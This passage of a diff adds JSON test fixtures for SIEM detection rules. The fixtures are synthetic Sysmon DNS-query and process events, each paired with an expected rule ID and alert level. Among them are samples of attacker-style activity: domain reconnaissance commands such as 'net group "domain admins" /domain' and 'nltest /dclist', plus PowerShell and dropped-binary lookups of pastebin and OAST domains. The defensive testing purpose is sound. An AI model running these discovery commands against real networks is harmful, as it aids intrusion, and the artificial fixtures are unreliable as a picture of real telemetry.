+    "sysmon": true,
+    "event_id": "22",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000179}",
+     "ProcessId": "99",
+     "QueryName": "example.com",
+     "QueryStatus": "0",
+     "QueryResults": "::ffff:192.0.2.20;",
+     "Image": "C:\\Windows\\System32\\rundll32.exe",
+     "User": "WIN-SANDBOX\\user"
+    }
+   },
+   "expect_rule": "134090",
+   "note": "rundll32 DNS query",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "22",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000180}",
+     "ProcessId": "99",
+     "QueryName": "example.com",
+     "QueryStatus": "0",
+     "QueryResults": "::ffff:192.0.2.20;",
+     "Image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+     "User": "WIN-SANDBOX\\user"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: browser query"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "22",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000181}",
+     "ProcessId": "99",
+     "QueryName": "pastebin.com",
+     "QueryStatus": "0",
+     "QueryResults": "::ffff:192.0.2.20;",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "User": "WIN-SANDBOX\\user"
+    }
+   },
+   "expect_rule": "134091",
+   "note": "PowerShell resolves pastebin",
+   "expect_level": 8
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "22",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000182}",
+     "ProcessId": "99",
+     "QueryName": "x1y2.oast.fun",
+     "QueryStatus": "0",
+     "QueryResults": "::ffff:192.0.2.20;",
+     "Image": "C:\\Users\\Public\\x.exe",
+     "User": "WIN-SANDBOX\\user"
+    }
+   },
+   "expect_rule": "134091",
+   "note": "OAST lookup",
+   "expect_level": 8
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "22",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000183}",
+     "ProcessId": "99",
+     "QueryName": "pastebin.com",
+     "QueryStatus": "0",
+     "QueryResults": "::ffff:192.0.2.20;",
+     "Image": "C:\\Program Files\\Mozilla Firefox\\firefox.exe",
+     "User": "WIN-SANDBOX\\user"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: browser resolves pastebin"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "22",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000184}",
+     "ProcessId": "99",
+     "QueryName": "cdn.discordapp.com",
+     "QueryStatus": "0",
+     "QueryResults": "::ffff:192.0.2.20;",
+     "Image": "C:\\Users\\user\\AppData\\Local\\Discord\\app-1.0\\Discord.exe",
+     "User": "WIN-SANDBOX\\user"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: Discord client"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000185}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\whoami.exe",
+     "OriginalFileName": "whoami.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000186}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "cmd.exe /C whoami /all",
+     "CommandLine": "whoami /all"
+    }
+   },
+   "expect_rule": "134095",
+   "note": "discovery base under built-in 92032 (cmd /C parent)",
+   "expect_level": 3
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000187}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\notepad.exe",
+     "OriginalFileName": "notepad.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000188}",
+     "ParentImage": "C:\\Windows\\explorer.exe",
+     "ParentCommandLine": "\"C:\\Windows\\explorer.exe\"",
+     "CommandLine": "notepad.exe"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: not a discovery tool"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000193}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\whoami.exe",
+     "OriginalFileName": "whoami.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-9999-0000-0000-00000000aaaa}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "whoami /groups"
+    }
+   },
+   "expect_rule": "134096",
+   "note": "five different discovery tools from one parent",
+   "expect_level": 10,
+   "before": [
+    {
+     "sysmon": true,
+     "event_id": "1",
+     "data": {
+      "UtcTime": "2026-12-10 00:00:00.000",
+      "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000189}",
+      "ProcessId": "4242",
+      "Image": "C:\\Windows\\System32\\ipconfig.exe",
+      "OriginalFileName": "ipconfig.exe",
+      "User": "WIN-SANDBOX\\user",
+      "IntegrityLevel": "High",
+      "Hashes": "SHA256=00",
+      "ParentProcessGuid": "{f7867fdb-9999-0000-0000-00000000aaaa}",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+      "CommandLine": "ipconfig /all"
+     }
+    },
+    {
+     "sysmon": true,
+     "event_id": "1",
+     "data": {
+      "UtcTime": "2026-12-10 00:00:00.000",
+      "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000190}",
+      "ProcessId": "4242",
+      "Image": "C:\\Windows\\System32\\systeminfo.exe",
+      "OriginalFileName": "systeminfo.exe",
+      "User": "WIN-SANDBOX\\user",
+      "IntegrityLevel": "High",
+      "Hashes": "SHA256=00",
+      "ParentProcessGuid": "{f7867fdb-9999-0000-0000-00000000aaaa}",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+      "CommandLine": "systeminfo"
+     }
+    },
+    {
+     "sysmon": true,
+     "event_id": "1",
+     "data": {
+      "UtcTime": "2026-12-10 00:00:00.000",
+      "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000191}",
+      "ProcessId": "4242",
+      "Image": "C:\\Windows\\System32\\net.exe",
+      "OriginalFileName": "net.exe",
+      "User": "WIN-SANDBOX\\user",
+      "IntegrityLevel": "High",
+      "Hashes": "SHA256=00",
+      "ParentProcessGuid": "{f7867fdb-9999-0000-0000-00000000aaaa}",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+      "CommandLine": "net group \"domain admins\" /domain"
+     }
+    },
+    {
+     "sysmon": true,
+     "event_id": "1",
+     "data": {
+      "UtcTime": "2026-12-10 00:00:00.000",
+      "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000192}",
+      "ProcessId": "4242",
+      "Image": "C:\\Windows\\System32\\nltest.exe",
+      "OriginalFileName": "nltest.exe",
+      "User": "WIN-SANDBOX\\user",
+      "IntegrityLevel": "High",
+      "Hashes": "SHA256=00",
+      "ParentProcessGuid": "{f7867fdb-9999-0000-0000-00000000aaaa}",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+      "CommandLine": "nltest /dclist:example.com"
+     }
+    }
+   ]
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000194}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\ipconfig.exe",
+     "OriginalFileName": "ipconfig.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-9999-0000-0000-00000000bbbb}",
+     "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\"",
+     "CommandLine": "ipconfig /displaydns"
+    }
+   },
+   "expect_rule": "134095",
+   "note": "negative: the same tool five times from one parent is not a burst",
+   "expect_level": 3,
+   "repeat": 5
+  }
+ ]
+}
